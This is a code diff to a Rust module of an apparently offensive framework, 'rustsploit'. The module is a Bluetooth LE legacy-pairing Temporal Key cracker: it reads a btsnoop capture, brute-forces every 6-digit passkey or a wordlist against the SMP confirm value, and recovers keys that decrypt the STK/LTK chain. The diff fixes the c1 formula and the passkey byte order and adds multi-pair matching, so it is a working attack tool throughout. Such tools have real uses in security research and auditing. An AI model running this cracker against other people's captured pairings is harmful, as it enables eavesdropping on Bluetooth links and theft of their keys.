@@ -10,10 +10,11 @@ pub fn info() -> ModuleInfo {
         name: "LE Legacy Pairing TK Cracker".to_string(),
         description: "Offline dictionary attack on the LE legacy-pairing Temporal Key: parses \
                       a btsnoop capture (setg bt_capture=/path), extracts the SMP Pairing \
-                      Confirm/Random + Pres/Preq/address bytes and recomputes c1 = AES-CMAC(TK, \
-                      r||pres||preq||iat||ia||rat||ra) for every candidate TK (6-digit \
-                      passkeys by default, wordlist via setg tk_wordlist). Recovered TKs \
-                      decrypt the STK → LTK chain. Pure offline crypto — no radio needed."
+                      Confirm/Random + Pres/Preq/address bytes and recomputes the spec \
+                      confirm value c1 = e(TK, e(TK, r XOR p1) XOR p2), with p1 = pres||preq||rat||iat \
+                      and p2 = 0^32||ia||ra (Core Spec Vol 3 Part H §2.9.2.4), for every candidate \
+                      TK (6-digit passkeys by default, wordlist via setg tk_wordlist). Recovered \
+                      TKs decrypt the STK → LTK chain. Pure offline crypto — no radio needed."
             .to_string(),
         authors: vec!["rustsploit contributors".to_string()],
         references: vec!["https://www.bluetooth.com/specifications/specs/".to_string()],
@@ -50,26 +51,42 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         smp_pdus.len()
     );
 
-    // Extract the confirm (master + slave) and random pair. For the standard
-    // attack we need: c_m (confirm from initiator), r_s (random from
-    // responder) → verify against TK with c1.
-    let confirm = smp_pdus
-        .iter()
-        .find(|p| p.opcode == SMP_PAIRING_CONFIRM && !p.sent_by_host)
-        .and_then(|p| fixed16(&p.data));
-    let random = smp_pdus
-        .iter()
-        .find(|p| p.opcode == SMP_PAIRING_RANDOM && p.sent_by_host)
-        .and_then(|p| fixed16(&p.data));
-
-    let (confirm, random) = match (confirm, random) {
-        (Some(c), Some(r)) => (c, r),
-        _ => anyhow::bail!(
-            "capture lacks the SMP Confirm/Random pair — sniff the legacy pairing first"
-        ),
-    };
-    crate::mprintln!("[*] Confirm: {}", crate::bluetooth::hex(&confirm));
-    crate::mprintln!("[*] Random:  {}", crate::bluetooth::hex(&random));
+    // Every confirm/random pair in the capture, in order. A confirm value is
+    // always computed from the random of the SAME side (initiator with
+    // initiator, responder with responder), so the cracker tries each
+    // (confirm, random) combination rather than assuming which side the
+    // parser tagged `sent_by_host` — a passive capture and a controller-side
+    // capture both crack. Cross-side combinations simply never match.
+    let mut confirms: Vec<[u8; 16]> = Vec::new();
+    let mut randoms: Vec<[u8; 16]> = Vec::new();
+    for p in &smp_pdus {
+        match p.opcode {
+            SMP_PAIRING_CONFIRM => {
+                if let Some(c) = fixed16(&p.data)
+                    && !confirms.contains(&c)
+                {
+                    confirms.push(c);
+                }
+            }
+            SMP_PAIRING_RANDOM => {
+                if let Some(r) = fixed16(&p.data)
+                    && !randoms.contains(&r)
+                {
+                    randoms.push(r);
+                }
+            }
+            _ => {}
+        }
+    }
+    if confirms.is_empty() || randoms.is_empty() {
+        anyhow::bail!("capture lacks an SMP Confirm/Random pair — sniff the legacy pairing first");
+    }
+    for c in &confirms {
+        crate::mprintln!("[*] Confirm: {}", crate::bluetooth::hex(c));
+    }
+    for r in &randoms {
+        crate::mprintln!("[*] Random:  {}", crate::bluetooth::hex(r));
+    }
 
     // Pres/Preq from the Pairing Request/Response PDUs (opcodes 0x01/0x02).
     let pres: [u8; 7] = smp_pdus
@@ -82,6 +99,26 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         .find(|p| p.opcode == 0x01)
         .map(|p| seven(&p.data))
         .unwrap_or([0u8; 7]);
+
+    // Address quadruple is CONSTANT across the capture — extract it once.
+    // (The old code re-parsed the whole capture inside the candidate loop,
+    // turning a 10^6-candidate run into 10^6 full capture parses.)
+    let addr = match btsnoop::extract_smp_addresses(&records) {
+        Ok(addr) => Some(addr),
+        Err(e) => {
+            tracing::debug!(
+                "addresses not in capture, using zero placeholders (TK match unlikely): {e:#}"
+            );
+            None
+        }
+    };
+    let zero_addr = btsnoop::SmpAddresses {
+        iat: 0,
+        ia: [0u8; 6],
+        rat: 0,
+        ra: [0u8; 6],
+    };
+    let addr = addr.as_ref().unwrap_or(&zero_addr);
 
     // Candidate TK space: all 6-digit passkeys (default) or a wordlist.
     let candidates: Vec<[u8; 16]> = if let Some(wl) = crate::tenant::resolve()
@@ -111,8 +148,12 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
     } else {
         (0u32..1_000_000)
             .map(|passkey| {
+                // Spec §2.9.3.1: TK is the 128-bit big-endian integer whose
+                // value is the 6-digit passkey — 12 leading zero octets, then
+                // the passkey most-significant octet first (not little-endian
+                // in the low 4 octets).
                 let mut tk = [0u8; 16];
-                tk[..4].copy_from_slice(&passkey.to_le_bytes());
+                tk[12..16].copy_from_slice(&passkey.to_be_bytes());
                 tk
             })
             .collect()
@@ -124,19 +165,25 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         if i % 100_000 == 0 && i > 0 {
             crate::mprintln!("  [*] {i} candidates tried ...");
         }
-        let computed = match btsnoop::extract_smp_addresses(&records) {
-            Ok(addr) => crypto_extra::smp_c1(
-                tk, &random, &pres, &preq, addr.iat, &addr.ia, addr.rat, &addr.ra,
-            )?,
-            Err(e) => {
-                tracing::debug!(
-                    "addresses not in capture, using zero placeholders (TK match unlikely): {e:#}"
-                );
-                crypto_extra::smp_c1(tk, &random, &pres, &preq, 0, &[0u8; 6], 0, &[0u8; 6])?
+        if ctx.is_cancelled() {
+            crate::meprintln!("[!] cancelled after {i} candidate TKs.");
+            break;
+        }
+        for confirm in &confirms {
+            for random in &randoms {
+                let computed = crypto_extra::smp_c1(
+                    tk, random, &pres, &preq, addr.iat, &addr.ia, addr.rat, &addr.ra,
+                )?;
+                if computed == *confirm {
+                    found = Some(*tk);
+                    break;
+                }
             }
-        };
-        if computed == confirm {
-            found = Some(*tk);
+            if found.is_some() {
+                break;
+            }
+        }
+        if found.is_some() {
             break;
         }
     }
